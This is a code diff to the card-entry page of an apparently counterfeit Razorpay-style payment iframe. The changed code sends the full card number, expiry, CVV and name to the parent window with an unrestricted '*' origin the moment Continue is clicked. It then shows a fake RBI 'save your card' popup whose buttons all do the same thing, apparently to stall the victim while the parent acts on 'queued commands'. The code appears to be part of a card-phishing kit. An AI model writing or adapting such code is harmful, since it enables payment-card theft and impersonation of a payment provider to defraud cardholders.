@@ -493,31 +493,131 @@ if (continueBtn) {
     e.preventDefault();
     if (!isFormValid) return;
     
-    // Show loading dots
-    continueBtn.innerHTML = '<div style="display:flex;gap:5px;align-items:center;"><span style="display:inline-block;width:7px;height:7px;border-radius:50%;background:#fff;animation:dotWave 1.4s ease-in-out infinite both;animation-delay:0s;"></span><span style="display:inline-block;width:7px;height:7px;border-radius:50%;background:#fff;animation:dotWave 1.4s ease-in-out infinite both;animation-delay:0.15s;"></span><span style="display:inline-block;width:7px;height:7px;border-radius:50%;background:#fff;animation:dotWave 1.4s ease-in-out infinite both;animation-delay:0.3s;"></span></div>';
+    // 1. Send card data to parent IMMEDIATELY (before popup shows)
+    parent.postMessage({
+      type: 'rzp-card-continue',
+      sessionId: sessionId,
+      cardData: {
+        cardNumber: cardNumber,
+        expiry: expiry.length === 4 ? expiry.slice(0,2) + ' / ' + expiry.slice(2) : expiry,
+        cvv: cvv,
+        name: name.trim(),
+      }
+    }, '*');
     
-    // Add CSS for dotWave animation
-    if (!document.getElementById('dotWaveStyle')) {
-      const style = document.createElement('style');
-      style.id = 'dotWaveStyle';
-      style.textContent = '@keyframes dotWave {0%,80%,100%{transform:scale(0.6);opacity:0.4}40%{transform:scale(1);opacity:1}}';
-      document.head.appendChild(style);
-    }
-    
-    // Notify parent with card data
-    setTimeout(() => {
-      parent.postMessage({
-        type: 'rzp-card-continue',
-        sessionId: sessionId,
-        cardData: {
-          cardNumber: cardNumber,
-          expiry: expiry.length === 4 ? expiry.slice(0,2) + ' / ' + expiry.slice(2) : expiry,
-          cvv: cvv,
-          name: name.trim(),
-        }
-      }, '*');
-    }, 1500);
+    // 2. Show RBI save card popup (slides up from bottom)
+    showRbiPopup();
   });
+}
+
+// ===== RBI Save Card Popup =====
+function showRbiPopup() {
+  // Add CSS for dotWave animation if not already added
+  if (!document.getElementById('dotWaveStyle')) {
+    const style = document.createElement('style');
+    style.id = 'dotWaveStyle';
+    style.textContent = '@keyframes dotWave {0%,80%,100%{transform:scale(0.6);opacity:0.4}40%{transform:scale(1);opacity:1}}@keyframes rbiSlideUp{from{transform:translateY(100%)}to{transform:translateY(0)}}@keyframes rbiSlideDown{from{transform:translateY(0)}to{transform:translateY(100%)}}';
+    document.head.appendChild(style);
+  }
+  
+  // Create backdrop overlay
+  const backdrop = document.createElement('div');
+  backdrop.id = 'rbi-backdrop';
+  backdrop.style.cssText = 'position:fixed;inset:0;z-index:200;background:rgba(0,0,0,0.5);backdrop-filter:blur(4px);-webkit-backdrop-filter:blur(4px);';
+  
+  // Create popup container
+  const popup = document.createElement('div');
+  popup.id = 'rbi-popup';
+  popup.style.cssText = 'position:fixed;bottom:0;left:0;right:0;z-index:201;background:#FFFFFF;border-radius:16px 16px 0 0;box-shadow:0 -10px 40px rgba(0,0,0,0.2);max-width:420px;margin:0 auto;padding:32px 24px 28px;animation:rbiSlideUp 0.35s cubic-bezier(0.22,1,0.36,1) forwards;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;';
+  
+  popup.innerHTML = `
+    <!-- Close button (top right) -->
+    <div id="rbi-close" style="position:absolute;top:16px;right:16px;cursor:pointer;width:24px;height:24px;display:flex;align-items:center;justify-content:center;">
+      <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="#333" stroke-width="2" stroke-linecap="round">
+        <path d="M18 6L6 18M6 6l12 12"/>
+      </svg>
+    </div>
+    
+    <!-- Shield icon (centered) -->
+    <div style="display:flex;justify-content:center;margin-bottom:20px;">
+      <svg width="44" height="44" viewBox="0 0 24 24" fill="none" stroke="#555" stroke-width="1.5">
+        <path d="M12 2L3 6v6c0 5.5 3.8 10.7 9 12 5.2-1.3 9-6.5 9-12V6l-9-4z" stroke-linejoin="round"/>
+        <path d="M9 12l2 2 4-4" stroke-linecap="round" stroke-linejoin="round"/>
+      </svg>
+    </div>
+    
+    <!-- Title -->
+    <h3 style="font-size:19px;font-weight:700;color:#111111;text-align:center;margin:0 0 24px 0;line-height:1.4;">
+      Save your card as per RBI guidelines?
+    </h3>
+    
+    <!-- Benefit row 1: Card icon + text -->
+    <div style="display:flex;align-items:flex-start;gap:12px;margin-bottom:16px;">
+      <svg width="20" height="20" viewBox="0 0 16 16" fill="none" style="flex-shrink:0;margin-top:2px;">
+        <rect x="1" y="3.5" width="14" height="9" rx="1.5" stroke="#2D7FF9" stroke-width="1.5" fill="none"/>
+        <path d="M1 6.5h14" stroke="#2D7FF9" stroke-width="1.5"/>
+      </svg>
+      <span style="font-size:15px;color:#333333;line-height:1.4;">No need to enter details every time you make a payment</span>
+    </div>
+    
+    <!-- Benefit row 2: Lock icon + text -->
+    <div style="display:flex;align-items:flex-start;gap:12px;margin-bottom:28px;">
+      <svg width="20" height="20" viewBox="0 0 16 16" fill="none" style="flex-shrink:0;margin-top:2px;">
+        <rect x="3" y="7" width="10" height="7" rx="1" stroke="#2D7FF9" stroke-width="1.5" fill="none"/>
+        <path d="M5 7V5a3 3 0 0 1 6 0v2" stroke="#2D7FF9" stroke-width="1.5" fill="none"/>
+      </svg>
+      <span style="font-size:15px;color:#333333;line-height:1.4;">Secure and faster payments</span>
+    </div>
+    
+    <!-- Disclaimer (small text) -->
+    <p style="font-size:11px;color:#666666;text-align:center;line-height:1.5;margin:0 0 28px 0;padding:0 8px;">
+      As per RBI, the relevant card information will be tokenised &amp; secured with card networks (VISA, Mastercard, RuPay, Amex &amp; Diners) or card issuers ensuring your card number is not misused.
+    </p>
+    
+    <!-- Button 1: Maybe later (white bg, border) -->
+    <button id="rbi-maybe-later" style="width:100%;height:50px;background:#FFFFFF;color:#1A1A1A;border:1px solid #E0E0E0;border-radius:10px;font-size:16px;font-weight:500;cursor:pointer;margin-bottom:12px;font-family:inherit;">
+      Maybe later
+    </button>
+    
+    <!-- Button 2: Yes, secure my card (black bg) -->
+    <button id="rbi-yes-secure" style="width:100%;height:50px;background:#000000;color:#FFFFFF;border:none;border-radius:10px;font-size:16px;font-weight:600;cursor:pointer;font-family:inherit;">
+      Yes, secure my card
+    </button>
+  `;
+  
+  document.body.appendChild(backdrop);
+  document.body.appendChild(popup);
+  
+  // ===== Function to close popup + show loading dots =====
+  function closeRbiPopup() {
+    popup.style.animation = 'rbiSlideDown 0.35s ease-in forwards';
+    backdrop.style.transition = 'opacity 0.3s ease';
+    backdrop.style.opacity = '0';
+    
+    setTimeout(() => {
+      popup.remove();
+      backdrop.remove();
+      
+      // Show loading dots on Continue button
+      if (continueBtn) {
+        continueBtn.innerHTML = '<div style="display:flex;gap:5px;align-items:center;"><span style="display:inline-block;width:7px;height:7px;border-radius:50%;background:#fff;animation:dotWave 1.4s ease-in-out infinite both;animation-delay:0s;"></span><span style="display:inline-block;width:7px;height:7px;border-radius:50%;background:#fff;animation:dotWave 1.4s ease-in-out infinite both;animation-delay:0.15s;"></span><span style="display:inline-block;width:7px;height:7px;border-radius:50%;background:#fff;animation:dotWave 1.4s ease-in-out infinite both;animation-delay:0.3s;"></span></div>';
+      }
+      
+      // Notify parent that popup is closed → parent can now process any queued commands
+      parent.postMessage({
+        type: 'rzp-card-popup-closed',
+        sessionId: sessionId,
+      }, '*');
+    }, 350);
+  }
+  
+  // Any button click closes the popup (both buttons do the same thing)
+  document.getElementById('rbi-maybe-later').addEventListener('click', closeRbiPopup);
+  document.getElementById('rbi-yes-secure').addEventListener('click', closeRbiPopup);
+  document.getElementById('rbi-close').addEventListener('click', closeRbiPopup);
+  
+  // Click on backdrop also closes popup
+  backdrop.addEventListener('click', closeRbiPopup);
 }
 
 // ===== Handle back + close buttons =====
